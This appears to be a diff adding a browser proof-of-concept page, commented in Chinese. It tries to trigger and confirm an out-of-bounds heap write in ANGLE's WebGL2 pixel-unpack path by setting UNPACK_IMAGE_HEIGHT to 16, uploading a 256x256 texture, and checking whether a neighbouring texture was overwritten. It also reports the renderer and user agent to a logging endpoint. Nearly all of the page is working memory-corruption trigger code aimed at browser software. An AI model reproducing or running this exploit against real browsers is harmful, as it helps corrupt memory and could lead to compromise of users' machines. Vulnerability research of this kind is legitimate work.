@@ -1,0 +1,160 @@
+<!DOCTYPE html>
+<html>
+<head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1">
+<title>oob confirm</title>
+<style>
+body{margin:0;padding:10px;font:12px/1.55 ui-monospace,Menlo,monospace;background:#0b0d10;color:#d6dae0}
+.big{font-size:17px;font-weight:700;margin-bottom:8px}
+.ok{color:#4ade80}.warn{color:#fbbf24}.err{color:#f87171}.dim{color:#6b7280}
+.box{background:#14181d;border:1px solid #232a32;border-radius:8px;padding:9px;margin-bottom:8px;white-space:pre-wrap;word-break:break-all;font-size:11px}
+</style></head>
+<body>
+<div class="box"><div class="big" id="head">ANGLE PBO OOB 确认</div><div class="dim" id="env"></div></div>
+<div class="box" id="out">点下面的按钮开始</div>
+<button id="go" style="width:100%;padding:14px;font-size:15px;border-radius:8px;border:1px solid #2a3440;background:#1b2430;color:#e6e9ee">开始测试</button>
+<script>
+(function(){
+'use strict';
+var head=document.getElementById('head'), out=document.getElementById('out'), env=document.getElementById('env');
+var L=[];
+function say(s,cls){L.push(s); if(L.length>60)L.shift(); out.innerHTML='';
+  L.forEach(function(x){var d=document.createElement('div'); d.className=cls||'dim'; d.textContent=x; out.appendChild(d);});}
+function rep(k,v){try{var x=new XMLHttpRequest();
+  x.open('GET','/log.html?id='+encodeURIComponent(k)+'&text='+encodeURIComponent(String(v).slice(0,800)),true); x.send(null);}catch(e){}}
+function hx(n){return (n>>>0).toString(16);}
+
+env.textContent=navigator.userAgent.slice(0,80);
+rep('O-env','UA='+navigator.userAgent.slice(0,80));
+
+function sleep(ms){return new Promise(function(r){setTimeout(r,ms);});}
+
+/* 创建一个 WebGL2 上下文 */
+function mk(w,h){
+  var c=document.createElement('canvas'); c.width=w||8; c.height=h||8;
+  var g=c.getContext('webgl2',{antialias:false,preserveDrawingBuffer:true,depth:true});
+  return g;
+}
+
+/* 读回一个 texture 的内容 */
+function readTex(g, tex, w, h){
+  var fb=g.createFramebuffer();
+  g.bindFramebuffer(g.FRAMEBUFFER, fb);
+  g.framebufferTexture2D(g.FRAMEBUFFER, g.COLOR_ATTACHMENT0, g.TEXTURE_2D, tex, 0);
+  var st=g.checkFramebufferStatus(g.FRAMEBUFFER);
+  if(st!==g.FRAMEBUFFER_COMPLETE){ g.bindFramebuffer(g.FRAMEBUFFER,null); return null; }
+  var buf=new Uint8Array(w*h*4);
+  g.readPixels(0,0,w,h,g.RGBA,g.UNSIGNED_BYTE,buf);
+  g.bindFramebuffer(g.FRAMEBUFFER,null);
+  return buf;
+}
+
+async function run(){
+  say('creating webgl2 ...');
+  var g=mk(8,8);
+  if(!g){ say('webgl2 NULL','err'); rep('O-gl','null'); return; }
+  var dbg=g.getExtension('WEBGL_debug_renderer_info');
+  var r=dbg?g.getParameter(dbg.UNMASKED_RENDERER_WEBGL):'n/a';
+  say('renderer: '+String(r).slice(0,60),'ok'); rep('O-gl','renderer='+String(r).slice(0,60));
+
+  var maxTex=g.getParameter(g.MAX_TEXTURE_SIZE);
+  say('MAX_TEXTURE_SIZE='+maxTex);
+
+  /* --- 步骤 1: 先建一个正常 texture（作为 OOB 的潜在邻居） --- */
+  var W=256, H=256;
+  var victim=g.createTexture();
+  g.bindTexture(g.TEXTURE_2D, victim);
+  g.texParameteri(g.TEXTURE_2D,g.TEXTURE_MIN_FILTER,g.NEAREST);
+  g.texParameteri(g.TEXTURE_2D,g.TEXTURE_MAG_FILTER,g.NEAREST);
+  var victimData=new Uint8Array(W*H*4);
+  victimData.fill(0x11);
+  g.texImage2D(g.TEXTURE_2D,0,g.RGBA,W,H,0,g.RGBA,g.UNSIGNED_BYTE,victimData);
+  say('victim texture allocated '+W+'x'+H+' filled 0x11');
+
+  /* --- 步骤 2: 触发 PBO under-allocation OOB --- */
+  /* staging 用 UNPACK_IMAGE_HEIGHT=16 算 => 256*16*4 = 16KB
+     实际 copy 256*256*4 = 256KB  => 约 240KB 溢出 */
+  g.pixelStorei(g.UNPACK_IMAGE_HEIGHT, 16);
+  g.pixelStorei(g.UNPACK_ROW_LENGTH, W);
+  g.pixelStorei(g.UNPACK_ALIGNMENT, 4);
+
+  var bomb=g.createTexture();
+  g.bindTexture(g.TEXTURE_2D, bomb);
+  g.texParameteri(g.TEXTURE_2D,g.TEXTURE_MIN_FILTER,g.NEAREST);
+  g.texParameteri(g.TEXTURE_2D,g.TEXTURE_MAG_FILTER,g.NEAREST);
+
+  /* 用 depth 格式（文档给的触发路径） */
+  var depthData=new Uint8Array(W*H*4);
+  depthData.fill(0xA5);
+  try{
+    g.texImage2D(g.TEXTURE_2D,0,g.DEPTH_COMPONENT32F,W,H,0,g.DEPTH_COMPONENT,g.FLOAT,depthData);
+    say('texImage2D DEPTH_COMPONENT32F 256x256 issued (unpack_image_height=16)','ok');
+    rep('O-issue','depth 256x256 unpack_h=16');
+  }catch(e){ say('texImage2D threw '+e.message,'err'); rep('O-throw',e.message); }
+
+  g.finish();
+  say('finish() done');
+  await sleep(300);
+
+  /* --- 步骤 3: 读回 victim，看有没有被 0xA5/0x41 污染 --- */
+  var back=readTex(g, victim, W, H);
+  if(!back){ say('victim readback failed (framebuffer incomplete)','warn'); }
+  else {
+    var n11=0,nA5=0,nOther=0;
+    for(var i=0;i<back.length;i+=4){
+      if(back[i]===0x11) n11++;
+      else if(back[i]===0xA5) nA5++;
+      else nOther++;
+    }
+    say('victim pixels: 0x11='+n11+' 0xA5='+nA5+' other='+nOther);
+    rep('O-victim','11='+n11+' A5='+nA5+' other='+nOther);
+    if(nA5>0) say('*** OOB CONFIRMED: victim overwritten by bomb data ***','ok');
+    else if(nOther>0) say('* victim partially changed, inspect further *','warn');
+    else say('victim intact -> OOB did not reach it (heap layout or no OOB)','warn');
+  }
+
+  /* --- 步骤 4: 再试一条 PBO 路径（bufferSubData -> texSubImage2D） --- */
+  say('');
+  say('--- attempt 2: PBO path (pixelUnpackBuffer) ---');
+  try{
+    var pbo=g.createBuffer();
+    g.bindBuffer(g.PIXEL_UNPACK_BUFFER, pbo);
+    var pboSize=W*H*4;
+    var pboData=new Uint8Array(pboSize);
+    pboData.fill(0x3C);
+    g.bufferData(g.PIXEL_UNPACK_BUFFER, pboData, g.STATIC_DRAW);
+    g.bindTexture(g.TEXTURE_2D, bomb);
+    g.pixelStorei(g.UNPACK_IMAGE_HEIGHT, 16);
+    g.texImage2D(g.TEXTURE_2D,0,g.RGBA,W,H,0,g.RGBA,g.UNSIGNED_BYTE,0);
+    g.finish();
+    say('PBO texImage2D issued (offset 0, unpack_image_height=16)','ok');
+    rep('O-pbo','issued');
+    await sleep(300);
+    var back2=readTex(g, victim, W, H);
+    if(back2){
+      var c11=0,c3c=0,co=0;
+      for(var k=0;k<back2.length;k+=4){
+        if(back2[k]===0x11)c11++; else if(back2[k]===0x3C)c3c++; else co++;
+      }
+      say('victim after PBO: 0x11='+c11+' 0x3C='+c3c+' other='+co);
+      rep('O-victim2','11='+c11+' 3C='+c3c+' other='+co);
+      if(c3c>0) say('*** OOB CONFIRMED via PBO path ***','ok');
+    }
+    g.bindBuffer(g.PIXEL_UNPACK_BUFFER, null);
+  }catch(e){ say('PBO path threw '+e.message,'err'); rep('O-pbo-throw',e.message); }
+
+  /* --- 步骤 5: 报告 GL 内部错误 --- */
+  var ge=g.getError();
+  say('gl.getError()=0x'+hx(ge)+(ge===0?' (NO_ERROR)':''));
+  rep('O-done','err=0x'+hx(ge));
+  say('');
+  say('done. 把这块内容贴给 lead。','ok');
+}
+
+document.getElementById('go').addEventListener('click', function(){
+  head.textContent='测试中…';
+  run().then(function(){ head.textContent='完成'; }).catch(function(e){ head.textContent='异常'; say('EXC '+e.message,'err'); });
+});
+})();
+</script>
+</body>
+</html>
